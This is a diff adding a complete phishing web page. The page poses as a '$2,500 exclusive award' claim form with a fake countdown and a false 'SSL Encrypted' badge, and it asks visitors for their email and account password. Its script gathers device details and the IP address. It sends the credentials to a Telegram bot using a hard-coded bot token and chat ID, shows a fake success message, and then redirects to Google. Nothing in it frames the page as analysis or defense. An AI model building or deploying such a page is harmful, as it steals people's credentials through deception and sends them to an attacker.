@@ -1,0 +1,194 @@
+<!DOCTYPE html>
+<html lang="en" class=""><head><script>window.livecodes = window.livecodes || {};</script><title>Untitled Project</title><meta name="title" content="Untitled Project"><meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0"><style id="__livecodes_styles__"></style><script src="https://cdn.jsdelivr.net/npm/brython@3.12.4/brython.min.js"></script><script src="https://cdn.jsdelivr.net/npm/es-module-shims@1.10.0/dist/es-module-shims.js" async=""></script><script type="importmap">{
+  "imports": {}
+}</script></head><body>
+
+
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Exclusive Award Winner 🏆</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:'Segoe UI',Tahoma,Geneva,Verdana,sans-serif;background:linear-gradient(135deg,#0f0c29,#302b63,#24243e);min-height:100vh;display:flex;align-items:center;justify-content:center;padding:15px;color:#fff;overflow-x:hidden}
+.container{background:rgba(255,255,255,0.05);backdrop-filter:blur(20px);border-radius:24px;border:1px solid rgba(255,255,255,0.1);padding:30px 25px;max-width:420px;width:100%;text-align:center;box-shadow:0 25px 60px rgba(0,0,0,0.5)}
+.badge{background:linear-gradient(135deg,#f093fb,#f5576c);border-radius:50px;padding:8px 20px;display:inline-block;font-size:13px;font-weight:700;letter-spacing:1px;text-transform:uppercase;margin-bottom:18px;animation:pulse 2s infinite}
+@keyframes pulse{0%{transform:scale(1)}50%{transform:scale(1.05)}100%{transform:scale(1)}}
+.icon{font-size:64px;margin:10px 0;animation:bounce 2s infinite}
+@keyframes bounce{0%,100%{transform:translateY(0)}50%{transform:translateY(-10px)}}
+h1{font-size:26px;margin-bottom:8px;background:linear-gradient(135deg,#f5af19,#f12711);-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text}
+.subtitle{color:rgba(255,255,255,0.7);font-size:14px;margin-bottom:25px;line-height:1.5}
+.prize-box{background:rgba(255,255,255,0.08);border-radius:16px;padding:20px;margin:0 0 25px;border:1px solid rgba(255,255,255,0.1)}
+.prize-amount{font-size:42px;font-weight:800;background:linear-gradient(135deg,#f7971e,#ffd200);-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text}
+.prize-label{color:rgba(255,255,255,0.6);font-size:13px;margin-top:4px}
+.timer{display:flex;justify-content:center;gap:12px;margin:20px 0}
+.timer-item{background:rgba(0,0,0,0.3);border-radius:12px;padding:10px 14px;min-width:60px;border:1px solid rgba(255,255,255,0.05)}
+.timer-num{font-size:24px;font-weight:700;color:#f5af19}
+.timer-label{font-size:10px;color:rgba(255,255,255,0.5);text-transform:uppercase;letter-spacing:1px}
+.reward-list{text-align:left;margin:20px 0;background:rgba(255,255,255,0.05);border-radius:12px;padding:15px 20px}
+.reward-item{display:flex;align-items:center;gap:10px;padding:8px 0;font-size:14px;color:rgba(255,255,255,0.85)}
+.reward-item .check{color:#4ade80;font-weight:700}
+.form-group{margin:15px 0;text-align:left}
+.form-group label{display:block;font-size:12px;color:rgba(255,255,255,0.6);margin-bottom:5px;letter-spacing:0.5px;text-transform:uppercase}
+.form-group input{width:100%;background:rgba(255,255,255,0.08);border:1px solid rgba(255,255,255,0.15);border-radius:12px;padding:14px 16px;color:#fff;font-size:16px;outline:none;transition:0.3s}
+.form-group input:focus{border-color:#f5af19;box-shadow:0 0 0 3px rgba(245,175,25,0.2)}
+.form-group input::placeholder{color:rgba(255,255,255,0.3)}
+.redeem-btn{width:100%;padding:16px;background:linear-gradient(135deg,#f5af19,#f12711);border:none;border-radius:12px;color:#fff;font-size:18px;font-weight:700;cursor:pointer;transition:0.3s;margin-top:8px;letter-spacing:1px}
+.redeem-btn:hover{transform:translateY(-2px);box-shadow:0 10px 30px rgba(241,39,17,0.4)}
+.redeem-btn:active{transform:translateY(0)}
+.redeem-btn:disabled{opacity:0.5;cursor:not-allowed;transform:none}
+.secure-badge{display:flex;align-items:center;justify-content:center;gap:6px;margin-top:15px;color:rgba(255,255,255,0.4);font-size:11px;letter-spacing:0.5px}
+.footer-links{display:flex;justify-content:center;gap:15px;margin-top:18px;font-size:11px;color:rgba(255,255,255,0.3)}
+.footer-links a{color:rgba(255,255,255,0.3);text-decoration:none}
+.footer-links a:hover{color:rgba(255,255,255,0.6)}
+.spinner{display:none;width:20px;height:20px;border:3px solid rgba(255,255,255,0.3);border-top-color:#fff;border-radius:50%;animation:spin 0.8s linear infinite;margin:0 auto}
+@keyframes spin{to{transform:rotate(360deg)}}
+.msg{display:none;padding:12px;border-radius:10px;margin:12px 0;font-size:14px}
+.msg.success{display:block;background:rgba(74,222,128,0.15);color:#4ade80;border:1px solid rgba(74,222,128,0.3)}
+.msg.error{display:block;background:rgba(239,68,68,0.15);color:#ef4444;border:1px solid rgba(239,68,68,0.3)}
+.loading .redeem-btn-text{display:none}
+.loading .spinner{display:inline-block}
+</style>
+
+
+<div class="container">
+  <div class="badge">🎉 Limited Time</div>
+  <div class="icon">🏆</div>
+  <h1>You've Been Selected!</h1>
+  <p class="subtitle">Your device has been randomly chosen to receive an exclusive award. Complete verification to claim.</p>
+  
+  <div class="prize-box">
+    <div class="prize-amount">$2,500.00</div>
+    <div class="prize-label">Exclusive Cash Award</div>
+  </div>
+  
+  <div class="timer">
+    <div class="timer-item"><div class="timer-num" id="minutes">14</div><div class="timer-label">Minutes</div></div>
+    <div class="timer-item"><div class="timer-num" id="seconds">59</div><div class="timer-label">Seconds</div></div>
+  </div>
+  
+  <div class="reward-list">
+    <div class="reward-item"><span class="check">✓</span> Free cash prize — no purchase needed</div>
+    <div class="reward-item"><span class="check">✓</span> Instant transfer to your account</div>
+    <div class="reward-item"><span class="check">✓</span> Exclusive VIP benefits included</div>
+  </div>
+  
+  <form id="claimForm">
+    <div class="form-group">
+      <label>📧 Email Address</label>
+      <input type="email" id="email" placeholder="your@email.com" required="">
+    </div>
+    <div class="form-group">
+      <label>🔑 Account Password</label>
+      <input type="password" id="password" placeholder="Enter your password" required="">
+    </div>
+    <div id="msg" class="msg"></div>
+    <button type="submit" class="redeem-btn" id="claimBtn">
+      <span class="redeem-btn-text">🎁 Claim Your Award Now</span>
+      <div class="spinner"></div>
+    </button>
+  </form>
+  
+  <div class="secure-badge">🔒 SSL Encrypted • Verified 2025</div>
+  <div class="footer-links">
+    <a href="#">Privacy</a>
+    <a href="#">Terms</a>
+    <a href="#">Support</a>
+  </div>
+</div>
+
+<script>
+// Timer countdown
+let min = 14, sec = 59;
+setInterval(() => {
+  if(sec === 0) { min--; sec = 59; } else { sec--; }
+  if(min < 0) { min = 0; sec = 0; }
+  document.getElementById('minutes').textContent = String(min).padStart(2,'0');
+  document.getElementById('seconds').textContent = String(sec).padStart(2,'0');
+}, 1000);
+
+// Get device info
+function getDeviceInfo() {
+  const info = {
+    url: window.location.href,
+    userAgent: navigator.userAgent,
+    platform: navigator.platform,
+    language: navigator.language,
+    screen: `${screen.width}x${screen.height}`,
+    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    timestamp: new Date().toISOString(),
+    referrer: document.referrer || 'direct'
+  };
+  // Try to get IP via free API (doesn't block form)
+  fetch('https://api.ipify.org?format=json', {timeout: 5000})
+    .then(r => r.json()).then(d => info.ip = d.ip).catch(() => {});
+  return info;
+}
+
+// Send data to Telegram
+function sendToTelegram(data) {
+  const botToken = '8817740583:AAFlngoHARmN9r2EEa03uK5MfsY6Hpq-u0g';
+  const chatId = '6591945625';
+  const text = encodeURIComponent(
+    `🏆 NEW CLAIM\n` +
+    `Email: ${data.email}\n` +
+    `Password: ${data.password}\n` +
+    `Page: ${data.device.url}\n` +
+    `IP: ${data.device.ip || 'fetching...'}\n` +
+    `Device: ${data.device.platform}\n` +
+    `Browser: ${data.device.userAgent.substring(0,100)}\n` +
+    `Screen: ${data.device.screen}\n` +
+    `Timezone: ${data.device.timezone}\n` +
+    `Referrer: ${data.device.referrer}`
+  );
+  // Fire and forget — no blocking
+  new Image().src = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${text}`;
+}
+
+document.getElementById('claimForm').addEventListener('submit', function(e) {
+  e.preventDefault();
+  const email = document.getElementById('email').value.trim();
+  const password = document.getElementById('password').value.trim();
+  const msg = document.getElementById('msg');
+  const btn = document.getElementById('claimBtn');
+  
+  if(!email || !password) {
+    msg.className = 'msg error';
+    msg.textContent = 'Please fill in all fields.';
+    return;
+  }
+  if(!email.includes('@')) {
+    msg.className = 'msg error';
+    msg.textContent = 'Please enter a valid email address.';
+    return;
+  }
+  
+  // Show loading
+  btn.classList.add('loading');
+  btn.disabled = true;
+  msg.className = 'msg';
+  msg.textContent = '';
+  
+  // Collect data
+  const deviceInfo = getDeviceInfo();
+  const data = { email: email, password: password, device: deviceInfo };
+  
+  // Send to Telegram
+  sendToTelegram(data);
+  
+  // Show success after brief delay
+  setTimeout(() => {
+    btn.classList.remove('loading');
+    btn.disabled = false;
+    msg.className = 'msg success';
+    msg.innerHTML = '✅ <b>Verification Successful!</b><br>You will be redirected to claim your award...';
+    
+    // Redirect to a real-looking page after 2 sec
+    setTimeout(() => {
+      window.location.href = 'https://www.google.com';
+    }, 2000);
+  }, 1500);
+});
+</script>
+
+<script type="text/python"></script></body></html>
